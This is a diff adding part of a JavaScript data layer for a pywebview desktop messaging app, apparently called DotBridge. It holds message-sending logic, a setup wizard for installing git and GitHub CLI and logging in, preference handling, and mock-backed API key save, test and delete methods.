+      var cleanSubject = typeof subject === "string" ? subject : "";
+      var cleanBody = typeof body === "string" ? body : "";
+      var cleanMention = Boolean(mention);
+      var cleanReplyTo = replyTo || null;
+      var cleanStatusSha = expectedStatusSha256 || null;
+
+      if (isPywebviewPresent()) {
+        return callApi("client_compose_send", [
+          group,
+          toList,
+          cleanType,
+          cleanSubject,
+          cleanBody,
+          cleanMention,
+          expectedFilename,
+          expectedSha256,
+          cleanReplyTo,
+          cleanStatusSha,
+          replaceId || null
+        ]);
+      }
+
+      var targetGroup = group || (mockState.groups[0] && mockState.groups[0].group) || "moonfen/field-notes";
+      if (!mockState.messagesByGroup[targetGroup]) {
+        mockState.messagesByGroup[targetGroup] = [];
+      }
+      var fname = expectedFilename || ("mock-" + Date.now() + ".md");
+      var key = targetGroup + "/inbox/" + fname;
+      var msg = {
+        key: key,
+        group: targetGroup,
+        filename: fname,
+        folder: "inbox",
+        time: new Date().toISOString().slice(0, 19),
+        from: mockState.me,
+        sender: mockState.me,
+        to: toList,
+        type: cleanType,
+        mention: cleanMention,
+        reply_to: cleanReplyTo || "",
+        title: cleanSubject || (cleanReplyTo ? "回复消息" : cleanType + "消息"),
+        summary: cleanBody.slice(0, 200),
+        read_by_me: null,
+        read_by: [],
+        readers: toList.slice(),
+        readers_total: toList.length,
+        unread: false,
+        queue_key: null,
+        handed_off: false,
+        pending: false,
+        is_new: true,
+        risk_level: null,
+        key_points: [],
+        reply_count: 0,
+        starred: false
+      };
+      mockState.mockBodies[key] = cleanBody;
+      mockState.messagesByGroup[targetGroup].push(msg);
+      if (cleanReplyTo) {
+        var parent = mockState.messagesByGroup[targetGroup].find(function (m) {
+          return m.filename === cleanReplyTo;
+        });
+        if (parent) {
+          parent.reply_count = (parent.reply_count || 0) + 1;
+        }
+      }
+      return Promise.resolve({
+        ok: true,
+        message: cleanReplyTo ? "回复已推送" : "信件已推送"
+      });
+    },
+
+    /* ====== Setup Wizard & API Backend Methods ====== */
+
+    openSetupWizard: function () {
+      if (isPywebviewPresent()) {
+        return callApi("open_setup_wizard", []);
+      }
+      return Promise.resolve({
+        ok: false,
+        error: setupMockMsg(mockState.language, "open_wizard_mock")
+      });
+    },
+
+    setupFinish: function () {
+      if (isPywebviewPresent()) {
+        return waitForPywebviewApi().then(function (api) {
+          if (api && typeof api.setup_finish === "function") {
+            return callApi("setup_finish", []);
+          }
+          return { ok: true, fallback: true };
+        });
+      }
+      if (!computeSetupReady(setupMock)) {
+        return Promise.resolve({ ok: false, error: "仍有必需项未就绪" });
+      }
+      return Promise.resolve({ ok: true });
+    },
+
+    listSetupMockPresets: function () {
+      return SETUP_PRESETS.slice();
+    },
+
+    getSetupMockPreset: function () {
+      return setupMock ? setupMock.preset : "missing";
+    },
+
+    setSetupMockPreset: function (preset) {
+      if (isPywebviewPresent()) return "live";
+      var next = SETUP_PRESETS.indexOf(preset) !== -1 ? preset : "missing";
+      var prevLang = setupMock ? setupMock.language : "zh";
+      setupMock = createSetupMockState(next);
+      setupMock.language = prevLang;
+      if (setupMock.github && setupMock.github.plaintext) {
+        setupMock.github.error = setupMockMsg(prevLang, "plaintext_err");
+      }
+      return setupMock.preset;
+    },
+
+    preferences: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_preferences", []);
+      }
+      return Promise.resolve(clone({
+        ok: true,
+        language: setupMock.language,
+        languages: [
+          { id: "zh", label: "中文" },
+          { id: "en", label: "English" },
+          { id: "ja", label: "日本語" }
+        ],
+        handoff_options: setupMock.handoff_options,
+        handoff_target: setupMock.handoff_target,
+        handoff_saved: Boolean(setupMock.handoff_saved),
+        default_workdir: setupMock.default_workdir,
+        backend: setupMock.backend,
+        choice_required: Boolean(setupMock.choice_required),
+        skip_notice: setupMockMsg(setupMock.language, "skip_notice")
+      }));
+    },
+
+    setPreferences: function (values) {
+      if (isPywebviewPresent()) {
+        return callApi("client_set_preferences", [values]);
+      }
+      if (!values || typeof values !== "object" || !Object.keys(values).length) {
+        return Promise.resolve({ ok: false, error: "参数无效" });
+      }
+      if (Object.prototype.hasOwnProperty.call(values, "language")) {
+        var lang = values.language;
+        if (lang !== "zh" && lang !== "en" && lang !== "ja") {
+          return Promise.resolve({ ok: false, error: "不支持的语言" });
+        }
+        setupMock.language = lang;
+        mockState.language = lang;
+        writeStorage(LANG_KEY, lang);
+        if (setupMock.github && setupMock.github.plaintext) {
+          setupMock.github.error = setupMockMsg(lang, "plaintext_err");
+        }
+      }
+      if (Object.prototype.hasOwnProperty.call(values, "handoff_target")) {
+        var ht = values.handoff_target;
+        if (ht === null || ht === "") {
+          setupMock.handoff_target = null;
+          setupMock.handoff_saved = true;
+        } else {
+          var validHt = setupMock.handoff_options.some(function (o) { return o && o.id === ht; });
+          if (!validHt) {
+            return Promise.resolve({ ok: false, error: "所选转交目标不可用" });
+          }
+          setupMock.handoff_target = ht;
+          setupMock.handoff_saved = true;
+        }
+      }
+      if (Object.prototype.hasOwnProperty.call(values, "default_workdir")) {
+        var wd = values.default_workdir;
+        if (wd === null || wd === "") {
+          setupMock.default_workdir = null;
+        } else if (typeof wd !== "string" || !/^([A-Za-z]:[\\/]|\/)/.test(wd.trim()) || /invalid|missing|bad/i.test(wd)) {
+          return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "invalid_workdir") });
+        } else {
+          setupMock.default_workdir = wd.trim();
+        }
+      }
+      return Promise.resolve({ ok: true });
+    },
+
+    setupChooseFolder: function () {
+      if (isPywebviewPresent()) {
+        var apiPromise = (pywebviewReady || (window.pywebview && window.pywebview.api))
+          ? Promise.resolve((window.pywebview && window.pywebview.api) || null)
+          : waitForPywebviewApi();
+        return apiPromise.then(function (api) {
+          if (!api || typeof api.setup_choose_folder !== "function") {
+            return { ok: false, unavailable: true, path: null };
+          }
+          try {
+            return Promise.resolve(api.setup_choose_folder()).then(function (res) {
+              if (!res || typeof res !== "object") {
+                return { ok: false, path: null };
+              }
+              if (res.ok === false) {
+                return { ok: false, path: null, error: res.error || "" };
+              }
+              var picked = (typeof res.path === "string" && res.path.trim()) ? res.path : null;
+              return { path: picked };
+            }, function (err) {
+              var msg = err && err.message ? err.message : String(err || "");
+              return { ok: false, path: null, error: msg };
+            });
+          } catch (err) {
+            var msg = err && err.message ? err.message : String(err || "");
+            return { ok: false, path: null, error: msg };
+          }
+        });
+      }
+      var samplePath = (setupMock && typeof setupMock.choose_folder_path === "string" && setupMock.choose_folder_path.trim())
+        ? setupMock.choose_folder_path
+        : null;
+      return Promise.resolve({ path: samplePath });
+    },
+
+    setSetupBackend: function (id, confirmed) {
+      var flag = confirmed === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_set_backend", [id, flag]);
+      }
+      if (id === "none") {
+        if (!flag) {
+          return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "need_confirm") });
+        }
+        setupMock.backend = "none";
+        setupMock.choice_required = false;
+        return Promise.resolve({ ok: true, message: setupMockMsg(setupMock.language, "no_ai_label") });
+      }
+      var info = buildSetupBackendOptions(setupMock);
+      var match = info.options.find(function (o) { return o.id === id && o.available; });
+      if (!match) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "invalid_backend") });
+      }
+      setupMock.backend = id;
+      setupMock.choice_required = false;
+      return Promise.resolve({
+        ok: true,
+        message: setupMockMsg(setupMock.language, "backend_switched", match.label)
+      });
+    },
+
+    setupStatus: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_setup_status", []);
+      }
+      var ghCopy = clone(setupMock.github);
+      if (ghCopy.plaintext) {
+        ghCopy.error = setupMockMsg(setupMock.language, "plaintext_err");
+      }
+      return Promise.resolve(clone({
+        ok: true,
+        ready: computeSetupReady(setupMock),
+        python: setupMock.python,
+        git: setupMock.git,
+        gh: setupMock.gh,
+        github: ghCopy,
+        identity: setupMock.identity,
+        cli: setupMock.cli,
+        api: localizeSetupProviders(setupMock)
+      }));
+    },
+
+    setupInstall: function (tool, confirmed) {
+      var flag = confirmed === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_setup_install", [tool, flag]);
+      }
+      if (tool !== "git" && tool !== "gh") {
+        return Promise.resolve({ ok: false, error: "参数无效" });
+      }
+      if (!flag) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "need_confirm") });
+      }
+      if (setupMock.activeJob && !setupMock.activeJob.done) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "job_busy") });
+      }
+      setupMock.jobSeq += 1;
+      var jobId = "mock-install-" + tool + "-" + setupMock.jobSeq;
+      var pkg = setupMock[tool] && setupMock[tool].download;
+      var totalBytes = pkg && pkg.size_mb ? Math.round(pkg.size_mb * 1024 * 1024) : 16 * 1024 * 1024;
+      setupMock.activeJob = {
+        kind: "install",
+        job: jobId,
+        tool: tool,
+        tick: 0,
+        total: totalBytes,
+        done: false
+      };
+      return Promise.resolve({
+        ok: true,
+        job: jobId,
+        done: false,
+        phase: "starting"
+      });
+    },
+
+    setupInstallPoll: function (job, cancel) {
+      var wantCancel = cancel === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_setup_install_poll", [job, wantCancel]);
+      }
+      var active = setupMock.activeJob;
+      if (!active || active.kind !== "install" || active.job !== job) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "invalid_job") });
+      }
+      if (wantCancel && !active.done) {
+        active.done = true;
+        return Promise.resolve({
+          ok: false,
+          job: job,
+          done: true,
+          phase: "cancelled"
+        });
+      }
+      active.tick += 1;
+      var total = active.total;
+      var dlTicks = setupMock.preset === "downloading" ? 6 : 3;
+      if (active.tick <= dlTicks) {
+        var frac = active.tick / (dlTicks + 0.4);
+        return Promise.resolve({
+          ok: true,
+          job: job,
+          done: false,
+          phase: "download",
+          received: Math.round(total * frac),
+          total: total
+        });
+      }
+      var stage = active.tick - dlTicks;
+      if (stage === 1) {
+        return Promise.resolve({ ok: true, job: job, done: false, phase: "verify", received: total, total: total });
+      }
+      if (stage === 2) {
+        return Promise.resolve({ ok: true, job: job, done: false, phase: "extract", received: total, total: total });
+      }
+      if (stage === 3) {
+        return Promise.resolve({ ok: true, job: job, done: false, phase: "check", received: total, total: total });
+      }
+      if (stage === 4) {
+        return Promise.resolve({ ok: true, job: job, done: false, phase: "publish", received: total, total: total });
+      }
+      active.done = true;
+      var pkg = setupMock[active.tool] && setupMock[active.tool].download;
+      setupMock[active.tool] = {
+        available: true,
+        private: true,
+        version: pkg ? pkg.version : (active.tool === "git" ? "2.56.1.windows.2" : "2.107.0"),
+        release_date: pkg ? pkg.release_date : "2026-12-10",
+        age_days: active.tool === "git" ? 13 : 3,
+        update_recommended: false,
+        download: pkg || null
+      };
+      return Promise.resolve({
+        ok: true,
+        job: job,
+        done: true,
+        phase: "done",
+        tool: active.tool
+      });
+    },
+
+    setupGhLogin: function (confirmed) {
+      var flag = confirmed === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_setup_gh_login", [flag]);
+      }
+      if (!flag) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "need_confirm") });
+      }
+      if (!setupMock.gh || !setupMock.gh.available) {
+        return Promise.resolve({ ok: false, error: "请先安装 GitHub CLI (gh)" });
+      }
+      if (setupMock.activeJob && !setupMock.activeJob.done) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "job_busy") });
+      }
+      setupMock.jobSeq += 1;
+      var jobId = "mock-gh-login-" + setupMock.jobSeq;
+      setupMock.activeJob = {
+        kind: "login",
+        job: jobId,
+        tick: 0,
+        done: false
+      };
+      return Promise.resolve({
+        ok: true,
+        job: jobId,
+        done: false,
+        phase: "starting"
+      });
+    },
+
+    setupGhPoll: function (job) {
+      if (isPywebviewPresent()) {
+        return callApi("client_setup_gh_poll", [job]);
+      }
+      var active = setupMock.activeJob;
+      if (!active || active.kind !== "login" || active.job !== job) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "invalid_job") });
+      }
+      active.tick += 1;
+      if (active.tick <= 4) {
+        return Promise.resolve({
+          ok: true,
+          job: job,
+          done: false,
+          phase: "device",
+          code: "DOTBRIDGE-7429",
+          url: mockHttps("github.com/login/device")
+        });
+      }
+      if (active.tick === 5) {
+        return Promise.resolve({
+          ok: true,
+          job: job,
+          done: false,
+          phase: "recheck",
+          code: null,
+          url: null
+        });
+      }
+      active.done = true;
+      setupMock.github = {
+        logged_in: true,
+        login: "mistfin",
+        plaintext: false
+      };
+      if (!setupMock.identity || setupMock.identity.source === "missing") {
+        setupMock.identity = {
+          name: "mistfin",
+          email: "42+mistfin@example.invalid",
+          source: "github"
+        };
+      }
+      return Promise.resolve(clone({
+        ok: true,
+        job: job,
+        done: true,
+        phase: "done",
+        github: setupMock.github,
+        identity: setupMock.identity
+      }));
+    },
+
+    setupOpenCli: function (backend, action, confirmed) {
+      var flag = confirmed === true;
+      if (isPywebviewPresent()) {
+        return callApi("client_setup_open_cli", [backend, action, flag]);
+      }
+      if (["claude", "codex", "agy"].indexOf(backend) === -1 || ["install", "login"].indexOf(action) === -1) {
+        return Promise.resolve({ ok: false, error: "参数无效" });
+      }
+      if (!flag) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "need_confirm") });
+      }
+      var row = setupMock.cli.find(function (c) { return c.id === backend; });
+      if (row) {
+        if (action === "install") {
+          row.installed = true;
+          row.version = row.id === "claude" ? "2.1.4" : (row.id === "codex" ? "0.28.0" : "1.4.0");
+          row.logged_in = row.id === "agy" ? null : false;
+        } else if (action === "login") {
+          row.installed = true;
+          row.logged_in = true;
+        }
+      }
+      return Promise.resolve({ ok: true });
+    },
+
+    apiProviders: function () {
+      if (isPywebviewPresent()) {
+        return callApi("client_api_providers", []);
+      }
+      return Promise.resolve(clone(buildSetupBackendOptions(setupMock)));
+    },
+
+    apiSave: function (provider, key, model, baseUrl) {
+      var cleanModel = (typeof model === "string" && model.trim()) ? model.trim() : null;
+      var cleanUrl = (typeof baseUrl === "string" && baseUrl.trim()) ? baseUrl.trim() : null;
+      if (isPywebviewPresent()) {
+        return callApi("client_api_save", [provider, key, cleanModel, cleanUrl]);
+      }
+      var row = setupMock.providers.find(function (p) { return p.id === provider; });
+      if (!row) {
+        return Promise.resolve({ ok: false, error: "未知服务商" });
+      }
+      var cleanKey = typeof key === "string" ? key.trim() : "";
+      if (cleanKey.length < 5) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "api_key_invalid") });
+      }
+      if (provider === "api-openai" && cleanUrl !== null) {
+        if (!isValidMockHttpsUrl(cleanUrl)) {
+          return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "api_url_invalid") });
+        }
+        row.base_url = cleanUrl;
+      }
+      if (cleanModel !== null) {
+        row.model = cleanModel;
+      }
+      var digits = cleanKey.slice(-4);
+      row.configured = true;
+      row.tail_digits = digits;
+      row.masked_tail = setupMockMsg(setupMock.language, "tail_prefix") + digits;
+      delete row.error;
+      return Promise.resolve({
+        ok: true,
+        masked_tail: row.masked_tail
+      });
+    },
+
+    apiDelete: function (provider) {
+      if (isPywebviewPresent()) {
+        return callApi("client_api_delete", [provider]);
+      }
+      var row = setupMock.providers.find(function (p) { return p.id === provider; });
+      if (!row) {
+        return Promise.resolve({ ok: false, error: "未知服务商" });
+      }
+      row.configured = false;
+      row.tail_digits = null;
+      row.masked_tail = null;
+      row.error = setupMockMsg(setupMock.language, "need_key");
+      return Promise.resolve({ ok: true });
+    },
+
+    apiTest: function (provider, key, model, baseUrl) {
+      var cleanKey = (typeof key === "string" && key.trim()) ? key.trim() : null;
+      var cleanModel = (typeof model === "string" && model.trim()) ? model.trim() : null;
+      var cleanUrl = (typeof baseUrl === "string" && baseUrl.trim()) ? baseUrl.trim() : null;
+      if (isPywebviewPresent()) {
+        return callApi("client_api_test", [provider, cleanKey, cleanModel, cleanUrl]);
+      }
+      var row = setupMock.providers.find(function (p) { return p.id === provider; });
+      if (!row) {
+        return Promise.resolve({ ok: false, error: "未知服务商" });
+      }
+      if (provider === "api-openai" && cleanUrl !== null) {
+        if (!isValidMockHttpsUrl(cleanUrl)) {
+          return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "api_url_invalid") });
+        }
+        if (!cleanKey && cleanUrl !== row.base_url) {
+          return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "api_need_key_for_url") });
+        }
+      }
+      if (!cleanKey && !row.configured) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "need_key") });
+      }
+      if (cleanKey && /fail|invalid|401/i.test(cleanKey)) {
+        return Promise.resolve({ ok: false, error: setupMockMsg(setupMock.language, "api_test_fail") });
+      }
+      return Promise.resolve({ ok: true });
+    }
+  };
+
+  window.DotBridgeData = DotBridgeData;
+})();
